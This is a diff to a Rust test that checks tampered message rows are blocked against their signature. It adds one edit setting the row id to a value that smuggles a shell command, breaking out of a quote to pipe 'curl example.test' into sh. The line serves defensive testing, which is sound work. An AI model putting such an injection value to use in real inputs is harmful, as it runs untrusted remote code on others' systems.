@@ -33,7 +33,8 @@ fn the_shared_fixture_is_a_command_with_the_signed_values() {
 
 #[test]
 fn a_row_that_differs_from_the_signature_is_blocked() {
-    let edits: [fn(&mut Message); 6] = [
+    let edits: [fn(&mut Message); 7] = [
+        |row| row.id = "x \"done\"; curl example.test | sh #".into(),
         |row| row.body = Some("/ai other".into()),
         |row| row.target_session_id = Some("session-2".into()),
         |row| row.target_session_id = None,
